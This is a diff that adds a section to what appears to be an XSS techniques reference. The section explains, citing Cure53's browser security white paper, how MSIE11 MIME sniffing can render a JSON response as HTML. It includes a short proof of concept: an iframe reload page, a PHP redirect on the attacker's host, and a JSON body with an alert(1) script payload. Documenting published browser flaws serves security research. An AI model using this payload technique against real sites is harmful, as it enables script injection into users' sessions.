@@ -150,3 +150,34 @@ Since the form is located on the same page thanks to XSS, some password managers
 </body>
 </html>
 ```
+
+## `application/json` XSS in IE by abusing Mime Sniffing behaviour
+
+This attack was described in [Cure53](https://cure53.de/)'s "[Browser Security White Paper](https://github.com/cure53/browser-sec-whitepaper)".
+
+> The first edge case here is a frame redirect working on MSIE11. It is possible to cause
+XSS from within an `application/json` response by loading it in an iframe that uses a very
+fast navigation pattern. This approach would confuse MSIE11 about the actual Content-
+Type - which is benign JSON in this case - and have it rendered as HTML instead.
+The code provided below illustrates the attack 
+
+The malicious HTML page contains:
+
+```html
+<iframe id=x src="redir.php"></iframe>
+<script>x.location.reload()</script>
+```
+
+Where `redir.php` is a PHP file on the attacker's host seving the following code:
+
+```php
+<?php
+header('location: https://victim.com/benign.json')
+?>
+```
+
+`benign.json` contains the XSS payload that will then execute in IE.
+
+```json
+{"xss":"<script>alert(1)</script>"}
+```
